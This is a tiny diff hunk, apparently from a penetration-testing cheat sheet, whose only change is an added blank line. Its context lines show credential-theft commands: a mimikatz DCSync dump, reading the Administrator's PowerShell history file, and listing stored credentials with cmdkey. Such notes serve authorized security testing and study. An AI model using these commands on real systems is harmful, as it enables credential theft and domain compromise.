@@ -278,6 +278,7 @@ mimikatz # lsadump::dcsync /user:corp\<username>
 check history 
 `cat C:\Users\Administrator\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 ` 
+
 show credential info
 `cmdkey /list`
 
